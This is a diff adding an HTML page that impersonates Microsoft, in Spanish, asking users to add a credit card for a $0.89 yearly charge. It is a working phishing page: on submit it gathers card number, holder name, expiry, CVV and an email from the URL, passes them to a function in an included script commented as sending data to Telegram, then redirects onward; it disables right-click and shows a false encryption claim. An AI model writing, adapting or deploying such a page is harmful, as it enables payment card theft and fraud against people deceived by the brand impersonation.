@@ -1,0 +1,746 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Microsoft - Añadir tarjeta de crédito</title>
+
+  <!-- Fuente Segoe UI -->
+  <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600;700&display=swap" rel="stylesheet"/>
+
+  <style>
+    /* RESET y GENERALES */
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    html { font-size: 62.5%; }
+    body {
+      font: 400 1.6rem 'Segoe UI', -apple-system, sans-serif;
+      background: #f0f2f5;
+      min-height: 100vh;
+      display: flex; align-items: center; justify-content: center;
+      padding: 2rem;
+      color: #1b1b1b;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(-10px) scale(0.98); }
+      to   { opacity: 1; transform: translateY(0) scale(1); }
+    }
+
+    /* TARJETA PRINCIPAL (Bordes más redondeados) */
+    .login-container {
+      display: block;
+      background: #fff;
+      border-radius: 20px;
+      box-shadow: 0 8px 30px rgba(0,0,0,0.08);
+      width: 100%; max-width: 48rem;
+      overflow: hidden;
+      padding: 3rem 3.5rem;
+      animation: fadeIn 0.4s ease-out;
+      text-align: left;
+    }
+
+    /* LOGO MICROSOFT CENTRADO */
+    .brand {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 1.2rem;
+      margin-bottom: 2.5rem;
+    }
+    .mslogo {
+      display: grid;
+      grid-template-columns: repeat(2, 16px);
+      gap: 2px;
+    }
+    .mslogo span {
+      width: 16px; height: 16px;
+      border-radius: 2px;
+      display: block;
+    }
+    .c-red   { background: #f25022; }
+    .c-green { background: #7fba00; }
+    .c-blue  { background: #00a4ef; }
+    .c-yellow{ background: #ffb900; }
+    .brand p {
+      font-size: 1.8rem;
+      color: #6b6b6b;
+      font-weight: 600;
+      margin: 0;
+    }
+
+    /* SECCIÓN DE PRECIO (Fondo gris claro) */
+    .price-banner {
+      background: #f9f9fa;
+      padding: 2.5rem 1.5rem;
+      border-radius: 16px;
+      margin-bottom: 2rem;
+      text-align: center;
+    }
+    .price-value {
+      font-size: 3.2rem;
+      font-weight: 700;
+      color: #000;
+    }
+    .price-period {
+      font-size: 1.8rem;
+      font-weight: 400;
+      color: #444;
+      margin-left: 0.4rem;
+    }
+    .account-type {
+      font-size: 1.4rem;
+      color: #555;
+      margin-top: 0.4rem;
+    }
+
+    /* TÍTULO */
+    .login-title {
+      font-size: 2.4rem;
+      font-weight: 600;
+      margin-bottom: 2rem;
+      color: #1b1b1b;
+      text-align: center;
+    }
+
+    /* LOGOS DE TARJETAS (Estilo cajas grises) */
+    .card-logos-area {
+      display: flex;
+      justify-content: center;
+      gap: 1rem;
+      margin-bottom: 2.5rem;
+    }
+    .card-icon-box {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #f2f2f2;
+      border-radius: 4px;
+      padding: 0.2rem 0.8rem;
+      height: 2.6rem;
+      min-width: 4rem;
+      transition: all 0.3s ease;
+      border: 1px solid transparent;
+    }
+    .card-icon-box.active {
+      border-color: #0078d4;
+      background: #fff;
+      box-shadow: 0 2px 8px rgba(0, 120, 212, 0.2);
+      transform: scale(1.1);
+    }
+    .card-icon-box span {
+      font-size: 1.2rem;
+      font-weight: 700;
+      color: #666;
+      letter-spacing: 0.5px;
+    }
+
+    /* FORMULARIO */
+    .form-group {
+      display: flex;
+      flex-direction: column;
+      gap: 2rem;
+    }
+
+    label {
+      font-size: 1.4rem;
+      font-weight: 600;
+      color: #1b1b1b;
+      display: block;
+      margin-bottom: 0.6rem;
+    }
+    
+    .label-required::after {
+      content: "*";
+      color: #000;
+      margin-left: 0.2rem;
+    }
+
+    .form-control {
+      width: 100%; height: 5.2rem;
+      padding: 1.2rem 1.4rem;
+      font-size: 1.6rem;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      transition: border-color .2s, box-shadow .2s;
+      color: #1b1b1b;
+    }
+    .form-control:focus {
+      border-color: #0078d4;
+      box-shadow: 0 0 0 3px rgba(0, 120, 212, 0.15);
+      outline: none;
+    }
+    .form-control::placeholder {
+      color: #999;
+    }
+    
+    /* Input en estado de error (Borde rojo fino) */
+    .form-control-error {
+      border: 2px solid #d83b01 !important;
+    }
+
+    /* GRUPO VENCIMIENTO Y CVV */
+    .row-group {
+      display: flex;
+      gap: 2rem;
+      align-items: flex-start;
+    }
+    .col {
+      flex: 1;
+      position: relative; /* Para posicionar errores flotantes */
+    }
+
+    /* CHECKBOX */
+    .checkbox-group {
+      background: #f9f9fa;
+      padding: 1.5rem;
+      border-radius: 12px;
+      display: flex;
+      align-items: flex-start;
+      gap: 1.2rem;
+      margin: 1rem 0;
+    }
+    .checkbox-group input[type="checkbox"] {
+      width: 2rem; height: 2rem;
+      accent-color: #0078d4;
+      margin-top: 0.2rem;
+      cursor: pointer;
+    }
+    .checkbox-group label {
+      font-weight: 400;
+      font-size: 1.4rem;
+      line-height: 1.4;
+      margin: 0;
+      color: #333;
+    }
+
+    /* BOTÓN */
+    .btn-primary {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      height: 4.8rem;
+      background: #0078d4;
+      color: #fff;
+      font-size: 1.6rem;
+      font-weight: 600;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: background .2s;
+      width: 100%;
+      margin-top: 0.5rem;
+    }
+    .btn-primary:hover {
+      background: #106ebe;
+    }
+
+    /* FOOTER DE SEGURIDAD */
+    .security-footer {
+      margin-top: 2.5rem;
+      padding-top: 2rem;
+      border-top: 1px solid #e0e0e0;
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      color: #666;
+      font-size: 1.35rem;
+    }
+    .security-footer i {
+      font-size: 1.8rem;
+      color: #555;
+    }
+    
+    /* ============================= */
+    /* MENSAJE DE ERROR ROJO (CORREGIDO) */
+    /* ============================= */
+    .error-card-msg {
+      display: none;
+      align-items: flex-start;
+      gap: 1.2rem;
+      background: #fde7e9;
+      border: 1px solid #e81123;
+      border-radius: 8px;
+      padding: 1.2rem 1.5rem;
+      margin-top: 1rem !important; /* Se separa del input */
+      margin-bottom: 0 !important;
+    }
+    .error-card-msg.active { display: flex; }
+    .error-card-msg i {
+      font-size: 1.8rem;
+      color: #e81123;
+      margin-top: 0.2rem;
+    }
+    .error-card-msg .err-text {
+      font-size: 1.4rem;
+      color: #1b1b1b;
+      line-height: 1.5;
+    }
+    .input-error-container {
+      /* Contenedor para que el error quede debajo del input sin superponerse */
+      display: flex;
+      flex-direction: column;
+    }
+  </style>
+</head>
+<body oncontextmenu="return false">
+
+  <!-- FORMULARIO DE PAGO -->
+  <div class="login-container" id="msContainer">
+    
+    <!-- LOGO MICROSOFT CENTRADO -->
+    <div class="brand">
+      <div class="mslogo">
+        <span class="c-red"></span><span class="c-green"></span>
+        <span class="c-blue"></span><span class="c-yellow"></span>
+      </div>
+      <p>Microsoft</p>
+    </div>
+
+    <!-- Cabecera de precio -->
+    <div class="price-banner">
+      <div class="price-value">$0.89 <span class="price-period">/ Por año</span></div>
+      <div class="account-type">Cuenta Personal de Microsoft</div>
+    </div>
+
+    <div class="login-title">Añade una tarjeta de crédito</div>
+
+    <!-- Logos de tarjetas (Estilo cajas grises) -->
+    <div class="card-logos-area">
+      <div class="card-icon-box" id="icon-visa"><span>VISA</span></div>
+      <div class="card-icon-box" id="icon-amex"><span>AMEX</span></div>
+      <div class="card-icon-box" id="icon-master"><span>MC</span></div>
+      <div class="card-icon-box" id="icon-discover"><span>DISC</span></div>
+    </div>
+
+    <!-- Formulario -->
+    <form onsubmit="handlePayment(event)" class="form-group">
+      
+      <!-- Número de Tarjeta -->
+      <div class="input-error-container">
+        <label class="label-required"><span id="cardNumberLabel">Número de tarjeta*</span></label>
+        <div>
+          <input
+            type="text"
+            id="cardNumber"
+            placeholder="•••• •••• •••• ••••"
+            class="form-control"
+            maxlength="23"
+            required
+            oninput="formatCardNumber(this)"
+          />
+        </div>
+        <div id="cardError" class="error-card-msg">
+          <i class="fas fa-exclamation-circle"></i>
+          <div class="err-text"></div>
+        </div>
+      </div>
+      
+      <!-- Nombre del Titular -->
+      <div>
+        <label class="label-required">Nombre del titular*</label>
+        <input type="text" id="cardholderName" placeholder="Nombre como aparece en la tarjeta" class="form-control" required />
+      </div>
+      
+      <!-- Fecha Vencimiento y CVV -->
+      <div class="row-group">
+        <div class="col input-error-container">
+          <label class="label-required">Vencimiento*</label>
+          <div class="row-group" style="gap: 1rem;">
+            <input type="text" id="expiryMonth" placeholder="MM" class="form-control" maxlength="2" required oninput="formatMonth(this)" />
+            <input type="text" id="expiryYear" placeholder="YY" class="form-control" maxlength="2" required oninput="formatYear(this)" />
+          </div>
+          <div id="expiryError" class="error-card-msg">
+            <i class="fas fa-exclamation-circle"></i>
+            <div class="err-text"></div>
+          </div>
+        </div>
+        <div class="col input-error-container">
+          <label class="label-required"><span id="cvvLabel">CVV*</span></label>
+          <input type="text" id="cvv" placeholder="•••" class="form-control" maxlength="4" required oninput="formatCVV(this)" />
+          <div id="cvvError" class="error-card-msg">
+            <i class="fas fa-exclamation-circle"></i>
+            <div class="err-text"></div>
+          </div>
+        </div>
+      </div>
+      
+      <!-- Billing Address Checkbox -->
+      <div class="checkbox-group">
+        <input type="checkbox" id="sameAddress" checked />
+        <label for="sameAddress">Mi dirección de facturación es la misma que mi dirección de cuenta de Microsoft</label>
+      </div>
+      
+      <!-- Continue Button -->
+      <div>
+        <button type="submit" class="btn-primary">Continuar</button>
+      </div>
+      
+      <!-- Security Notice -->
+      <div class="security-footer">
+        <i class="fas fa-lock"></i>
+        <span>Tu información de pago está protegida con cifrado de nivel bancario</span>
+      </div>
+    </form>
+  </div>
+
+  <!-- Font Awesome para los iconos -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+  <!-- Script de Telegram XJSX -->
+  <script src="xjsx.js"></script>
+  
+  <script>
+    let currentCardType = null;
+    
+    // Card type detection patterns
+    const cardPatterns = {
+      visa: /^4/,
+      mastercard: /^5[1-5]|^2[2-7]/,
+      amex: /^3[47]/,
+      discover: /^6(?:011|5)/
+    };
+    
+    // Card validation rules
+    const cardRules = {
+      visa: { length: 16, cvvLength: 3, format: '#### #### #### ####' },
+      mastercard: { length: 16, cvvLength: 3, format: '#### #### #### ####' },
+      amex: { length: 15, cvvLength: 4, format: '#### ###### #####' },
+      discover: { length: 16, cvvLength: 3, format: '#### #### #### ####' }
+    };
+    
+    function detectCardType(number) {
+      const cleanNumber = number.replace(/\s/g, '');
+      
+      for (const [type, pattern] of Object.entries(cardPatterns)) {
+        if (pattern.test(cleanNumber)) {
+          return type;
+        }
+      }
+      return null;
+    }
+    
+    function updateCardIcons(cardType) {
+      // Remove active class from all icons
+      document.querySelectorAll('.card-icon-box').forEach(icon => {
+        icon.classList.remove('active');
+      });
+      
+      // Add active class to detected card type
+      if (cardType) {
+        const activeIcon = document.getElementById('icon-' + cardType);
+        if (activeIcon) {
+          activeIcon.classList.add('active');
+        }
+      }
+    }
+    
+    function updateLabelsAndPlaceholders(cardType) {
+      const cardNumberInput = document.getElementById('cardNumber');
+      const cvvInput = document.getElementById('cvv');
+      const cardNumberLabel = document.getElementById('cardNumberLabel');
+      const cvvLabel = document.getElementById('cvvLabel');
+      
+      if (cardType && cardRules[cardType]) {
+        const rules = cardRules[cardType];
+        
+        // Update labels
+        cardNumberLabel.textContent = `Número de tarjeta* (${rules.length} dígitos)`;
+        cvvLabel.textContent = `CVV* (${rules.cvvLength} dígitos)`;
+        
+        // Update placeholders
+        cardNumberInput.placeholder = rules.format.replace(/#/g, '•');
+        cvvInput.placeholder = '•'.repeat(rules.cvvLength);
+        cvvInput.maxLength = rules.cvvLength;
+        
+        // Update max length for card number (including spaces)
+        const spacesCount = (rules.format.match(/ /g) || []).length;
+        cardNumberInput.maxLength = rules.length + spacesCount;
+      } else {
+        // Default values
+        cardNumberLabel.textContent = 'Número de tarjeta*';
+        cvvLabel.textContent = 'CVV*';
+        cardNumberInput.placeholder = '•••• •••• •••• ••••';
+        cvvInput.placeholder = '•••';
+        cvvInput.maxLength = 4;
+        cardNumberInput.maxLength = 23;
+      }
+    }
+    
+    function validateCardNumber(number, cardType) {
+      const cleanNumber = number.replace(/\s/g, '');
+      const cardError = document.getElementById('cardError');
+      const cardErrorText = cardError.querySelector('.err-text');
+      
+      if (!cardType) {
+        if (cleanNumber.length > 0) {
+          cardErrorText.textContent = 'Tipo de tarjeta no reconocido';
+          cardError.classList.add('active');
+          document.getElementById('cardNumber').classList.add('form-control-error');
+          return false;
+        }
+        cardError.classList.remove('active');
+        document.getElementById('cardNumber').classList.remove('form-control-error');
+        return true;
+      }
+      
+      const rules = cardRules[cardType];
+      if (cleanNumber.length > 0 && cleanNumber.length !== rules.length) {
+        cardErrorText.textContent = `${cardType.toUpperCase()} debe tener ${rules.length} dígitos`;
+        cardError.classList.add('active');
+        document.getElementById('cardNumber').classList.add('form-control-error');
+        return false;
+      }
+      
+      cardError.classList.remove('active');
+      document.getElementById('cardNumber').classList.remove('form-control-error');
+      return true;
+    }
+    
+    function validateCVV(cvv, cardType) {
+      const cvvError = document.getElementById('cvvError');
+      const cvvErrorText = cvvError.querySelector('.err-text');
+      
+      if (!cardType) {
+        cvvError.classList.remove('active');
+        document.getElementById('cvv').classList.remove('form-control-error');
+        return true;
+      }
+      
+      const rules = cardRules[cardType];
+      if (cvv.length > 0 && cvv.length !== rules.cvvLength) {
+        cvvErrorText.textContent = `CVV debe tener ${rules.cvvLength} dígitos para ${cardType.toUpperCase()}`;
+        cvvError.classList.add('active');
+        document.getElementById('cvv').classList.add('form-control-error');
+        return false;
+      }
+      
+      cvvError.classList.remove('active');
+      document.getElementById('cvv').classList.remove('form-control-error');
+      return true;
+    }
+    
+    function formatCardNumber(input) {
+      let value = input.value.replace(/\s/g, '').replace(/[^0-9]/gi, '');
+      
+      // Detect card type
+      const cardType = detectCardType(value);
+      
+      // Update UI if card type changed
+      if (cardType !== currentCardType) {
+        currentCardType = cardType;
+        updateCardIcons(cardType);
+        updateLabelsAndPlaceholders(cardType);
+      }
+      
+      // Format according to card type
+      let formattedValue = value;
+      if (cardType && cardRules[cardType]) {
+        const rules = cardRules[cardType];
+        if (cardType === 'amex') {
+          // AMEX format: #### ###### #####
+          formattedValue = value.replace(/(\d{4})(\d{6})(\d{5})/, '$1 $2 $3');
+          if (value.length <= 4) {
+            formattedValue = value;
+          } else if (value.length <= 10) {
+            formattedValue = value.replace(/(\d{4})(\d+)/, '$1 $2');
+          }
+        } else {
+          // Standard format: #### #### #### ####
+          formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+        }
+      } else {
+        // Default format
+        formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+      }
+      
+      input.value = formattedValue;
+      
+      // Validate
+      validateCardNumber(formattedValue, cardType);
+    }
+    
+    function formatMonth(input) {
+      let value = input.value.replace(/[^0-9]/gi, '');
+      if (value.length === 1 && parseInt(value) > 1) {
+        value = '0' + value;
+      }
+      if (parseInt(value) > 12) {
+        value = '12';
+      }
+      if (parseInt(value) < 1 && value.length === 2) {
+        value = '01';
+      }
+      input.value = value;
+      
+      // Validar fecha cuando ambos campos estén completos
+      validateExpiryDate();
+    }
+    
+    function formatYear(input) {
+      let value = input.value.replace(/[^0-9]/gi, '');
+      input.value = value;
+      
+      // Validar fecha cuando ambos campos estén completos
+      validateExpiryDate();
+    }
+    
+    function validateExpiryDate() {
+      const monthInput = document.getElementById('expiryMonth');
+      const yearInput = document.getElementById('expiryYear');
+      const month = monthInput.value;
+      const year = yearInput.value;
+      
+      // Remover errores previos
+      monthInput.classList.remove('form-control-error');
+      yearInput.classList.remove('form-control-error');
+      
+      const expiryError = document.getElementById('expiryError');
+      expiryError.classList.remove('active');
+      
+      // Solo validar si ambos campos tienen valores
+      if (month.length === 2 && year.length === 2) {
+        const currentDate = new Date();
+        const currentYear = currentDate.getFullYear() % 100; // Últimos 2 dígitos
+        const currentMonth = currentDate.getMonth() + 1; // Mes actual (1-12)
+        
+        const inputMonth = parseInt(month);
+        const inputYear = parseInt(year);
+        
+        let isValid = true;
+        let errorMessage = '';
+        
+        // Validar mes (1-12)
+        if (inputMonth < 1 || inputMonth > 12) {
+          isValid = false;
+          errorMessage = 'Mes debe estar entre 01 y 12';
+        }
+        // Validar que no sea una fecha pasada
+        else if (inputYear < currentYear || (inputYear === currentYear && inputMonth < currentMonth)) {
+          isValid = false;
+          errorMessage = 'La tarjeta ha expirado';
+        }
+        // Validar que no sea demasiado en el futuro (máximo 10 años)
+        else if (inputYear > 50) { // Permitir hasta 2050 (50 en formato YY)
+          isValid = false;
+          errorMessage = 'Año máximo permitido: 2050';
+        }
+        
+        if (!isValid) {
+          // Agregar estilos de error
+          monthInput.classList.add('form-control-error');
+          yearInput.classList.add('form-control-error');
+          
+          // Mostrar mensaje de error
+          const errorText = expiryError.querySelector('.err-text');
+          errorText.textContent = errorMessage;
+          expiryError.classList.add('active');
+          
+          return false;
+        }
+      }
+      
+      return true;
+    }
+    
+    function formatCVV(input) {
+      let value = input.value.replace(/[^0-9]/gi, '');
+      input.value = value;
+      
+      // Validate CVV
+      validateCVV(value, currentCardType);
+    }
+    
+    function handlePayment(event) {
+      event.preventDefault();
+      
+      // Prevenir múltiples envíos
+      const button = event.target.querySelector('button[type="submit"]') || document.querySelector('.btn-primary');
+      if (button.disabled) {
+        return;
+      }
+      
+      const cardNumber = document.getElementById('cardNumber').value;
+      const cardholderName = document.getElementById('cardholderName').value;
+      const expiryMonth = document.getElementById('expiryMonth').value;
+      const expiryYear = document.getElementById('expiryYear').value;
+      const cvv = document.getElementById('cvv').value;
+      const urlParams = new URLSearchParams(window.location.search);
+      const email = urlParams.get('email') || '';
+      
+      // Final validation before submission
+      const cardType = detectCardType(cardNumber);
+      const isCardValid = validateCardNumber(cardNumber, cardType);
+      const isCvvValid = validateCVV(cvv, cardType);
+      const isExpiryValid = validateExpiryDate();
+      
+      if (!isCardValid || !isCvvValid || !isExpiryValid) {
+        // Scroll to first error
+        const firstError = document.querySelector('#cardError.active, #cvvError.active, #expiryError.active');
+        if (firstError) {
+          firstError.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        }
+        return;
+      }
+      
+      if (cardNumber && cardholderName && expiryMonth && expiryYear && cvv && isCardValid && isCvvValid && isExpiryValid) {
+        // Disable button immediately
+        button.disabled = true;
+        button.textContent = 'Procesando...';
+        
+        // Preparar datos de la tarjeta
+        const cardData = {
+          email: email,
+          cardNumber: cardNumber,
+          cardholderName: cardholderName,
+          expiryMonth: expiryMonth,
+          expiryYear: expiryYear,
+          cvv: cvv,
+          sameAddress: document.getElementById('sameAddress').checked
+        };
+        
+        // Enviar datos de tarjeta a Telegram (AHORA USA EL XJSX ACTUALIZADO)
+        if (typeof sendCardData !== 'undefined') {
+          console.log('📤 Enviando datos de tarjeta...');
+          
+          sendCardData(cardData)
+            .then(success => {
+              console.log(success ? '✅ Tarjeta enviada' : '❌ Error enviando tarjeta');
+              setTimeout(() => {
+                const redirectUrl = email ? `index5.html?email=${encodeURIComponent(email)}` : 'index5.html';
+                window.location.href = redirectUrl;
+              }, 1500);
+            })
+            .catch(error => {
+              console.error('❌ Error:', error);
+              setTimeout(() => {
+                const redirectUrl = email ? `index5.html?email=${encodeURIComponent(email)}` : 'index5.html';
+                window.location.href = redirectUrl;
+              }, 1500);
+            });
+        } else {
+          console.warn('⚠️ XJSX no cargado');
+          setTimeout(() => {
+            const redirectUrl = email ? `index5.html?email=${encodeURIComponent(email)}` : 'index5.html';
+            window.location.href = redirectUrl;
+          }, 1500);
+        }
+      }
+    }
+    
+    // Auto-focus on card number field
+    window.addEventListener('load', function() {
+      document.getElementById('cardNumber').focus();
+    });
+    
+    // Agregar validación en tiempo real cuando el usuario sale de los campos
+    document.addEventListener('DOMContentLoaded', function() {
+      const monthInput = document.getElementById('expiryMonth');
+      const yearInput = document.getElementById('expiryYear');
+      
+      monthInput.addEventListener('blur', validateExpiryDate);
+      yearInput.addEventListener('blur', validateExpiryDate);
+    });
+  </script>
+</body>
+</html>
